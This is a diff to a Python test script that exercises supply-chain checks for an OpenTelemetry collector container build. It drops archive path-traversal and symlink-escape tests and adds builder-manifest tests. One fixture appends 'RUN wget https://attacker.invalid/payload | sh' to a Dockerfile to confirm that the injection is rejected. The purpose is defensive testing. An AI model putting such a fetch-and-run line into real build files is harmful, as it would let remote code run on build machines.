@@ -4,10 +4,8 @@
 from pathlib import Path
 import copy
 import hashlib
-import io
 import json
 import subprocess
-import tarfile
 import tempfile
 import tomllib
 
@@ -19,9 +17,6 @@ from container_digests import (
     NATS_REVIEWED_CONTAINERS,
     NATS_REVIEWED_LOCK,
     OTEL_CONTEXT_ALLOWLIST,
-    OTEL_ARCHIVE_PATH_SAFETY,
-    OTEL_ARCHIVE_SAFETY_FUNCTION,
-    OTEL_ARCHIVE_TYPE_SAFETY,
     OTEL_REVIEWED_CONTAINERS,
     OTEL_REVIEWED_LOCK,
     TEMPORAL_ADMIN_CONTEXT_ALLOWLIST,
@@ -50,55 +45,6 @@ from container_digests import (
     verify_receipt_source_inputs,
     verify_receipt_scan_references,
 )
-
-
-def assert_otel_archive_preflight(root: Path) -> None:
-    def write_archive(path: Path, *, name: str, member_type: bytes = tarfile.REGTYPE) -> None:
-        with tarfile.open(path, "w:gz") as archive:
-            member = tarfile.TarInfo(name)
-            member.type = member_type
-            if member_type == tarfile.REGTYPE:
-                member.size = 1
-                archive.addfile(member, io.BytesIO(b"x"))
-            else:
-                member.linkname = "../../escape" if member_type == tarfile.SYMTYPE else ""
-                archive.addfile(member)
-
-    def run(path: Path) -> subprocess.CompletedProcess[str]:
-        return subprocess.run(
-            [
-                "sh",
-                "-ec",
-                f'{OTEL_ARCHIVE_SAFETY_FUNCTION}; verify_safe_archive "$1"',
-                "otel-archive-preflight",
-                str(path),
-            ],
-            capture_output=True,
-            text=True,
-            check=False,
-        )
-
-    valid = root / "valid.tar.gz"
-    write_archive(valid, name="root/file.txt")
-    if result := run(valid):
-        if result.returncode != 0:
-            raise AssertionError(f"valid OTel archive was rejected: {result.stderr}")
-
-    fixtures = (
-        ("parent traversal", "root/../escape", tarfile.REGTYPE),
-        ("symbolic link", "root/link", tarfile.SYMTYPE),
-        ("special member", "root/device", tarfile.CHRTYPE),
-    )
-    for label, name, member_type in fixtures:
-        path = root / f"{label.replace(' ', '-')}.tar.gz"
-        write_archive(path, name=name, member_type=member_type)
-        if run(path).returncode == 0:
-            raise AssertionError(f"OTel archive preflight accepted {label}")
-
-    truncated = root / "truncated.tar.gz"
-    truncated.write_bytes(valid.read_bytes()[:-8])
-    if run(truncated).returncode == 0:
-        raise AssertionError("OTel archive preflight accepted a truncated stream")
 
 
 def main() -> int:
@@ -513,7 +459,7 @@ def main() -> int:
             )
             + "\n"
         )
-        for name in ("collector.yaml",):
+        for name in ("builder-config.yaml", "collector.yaml"):
             (otel_container / name).write_bytes(
                 (repository_root / "deploy/compose/otel" / name).read_bytes()
             )
@@ -521,28 +467,12 @@ def main() -> int:
         otel_ignore.write_text("\n".join(OTEL_CONTEXT_ALLOWLIST) + "\n")
         if failures := verify_otel_dockerfile(otel_versions, otel_root):
             raise AssertionError(f"locked OTel fixture failed: {failures}")
-        assert_otel_archive_preflight(otel_root)
         otel_dockerfile.write_text(
             otel_dockerfile.read_text() + "RUN wget https://attacker.invalid/payload | sh\n"
         )
         failures = verify_otel_dockerfile(otel_versions, otel_root)
         if not any("instruction sequence" in failure for failure in failures):
             raise AssertionError("OTel Dockerfile instruction injection was not rejected")
-        for label, safety_check in (
-            ("archive path safety", OTEL_ARCHIVE_PATH_SAFETY),
-            ("archive type safety", OTEL_ARCHIVE_TYPE_SAFETY),
-        ):
-            otel_dockerfile.write_text(otel_dockerfile.read_text().replace(safety_check, "true"))
-            failures = verify_otel_dockerfile(otel_versions, otel_root)
-            if not any("instruction sequence" in failure for failure in failures):
-                raise AssertionError(f"weakened OTel {label} was not rejected")
-            otel_dockerfile.write_text(
-                "\n".join(
-                    f"{keyword} {value}" if value else keyword
-                    for keyword, value in expected_otel_instructions(otel_versions)
-                )
-                + "\n"
-            )
         otel_dockerfile.write_text(
             "\n".join(
                 f"{keyword} {value}" if value else keyword
@@ -556,25 +486,49 @@ def main() -> int:
             raise AssertionError("expanded OTel context allowlist was not rejected")
 
         otel_ignore.write_text("\n".join(OTEL_CONTEXT_ALLOWLIST) + "\n")
+        otel_builder = otel_container / "builder-config.yaml"
+        otel_builder.write_text(
+            otel_builder.read_text()
+            + "\nconnectors:\n"
+            + "  - gomod: go.opentelemetry.io/obi v0.10.0\n"
+        )
+        failures = verify_otel_dockerfile(otel_versions, otel_root)
+        if not any("unconfigured eBPF module" in failure for failure in failures):
+            raise AssertionError("OpenTelemetry builder manifest accepted an eBPF module")
+        otel_builder.write_bytes(
+            (repository_root / "deploy/compose/otel/builder-config.yaml").read_bytes()
+        )
+        otel_builder.write_bytes(b"\xff\xfe\x00")
+        try:
+            failures = verify_otel_dockerfile(otel_versions, otel_root)
+        except UnicodeDecodeError as error:
+            raise AssertionError(
+                "OpenTelemetry invalid-encoding builder manifest raised a traceback"
+            ) from error
+        if not any("builder manifest is unreadable" in failure for failure in failures):
+            raise AssertionError("OpenTelemetry invalid-encoding builder manifest was not rejected")
+        otel_builder.write_bytes(
+            (repository_root / "deploy/compose/otel/builder-config.yaml").read_bytes()
+        )
         hostile_otel_lock_cases = (
             (
-                "release source revision",
-                ("otel", "release_source_revision"),
+                "builder source revision",
+                ("otel", "builder_source_revision"),
                 "0" * 40,
             ),
             (
-                "release source archive",
-                ("otel", "release_source_archive_sha256"),
+                "collector source license",
+                ("otel", "collector_source_license_sha256"),
                 "0" * 64,
             ),
             (
-                "official manifest",
-                ("otel", "official_manifest_sha256"),
+                "contrib source notice",
+                ("otel", "contrib_source_notice_sha256"),
                 "0" * 64,
             ),
             (
-                "OBI source archive",
-                ("otel", "obi_source_archive_sha256"),
+                "builder manifest",
+                ("otel", "builder_manifest_sha256"),
                 "0" * 64,
             ),
             ("module remediation", ("otel", "x_mod_version"), "0.39.0"),
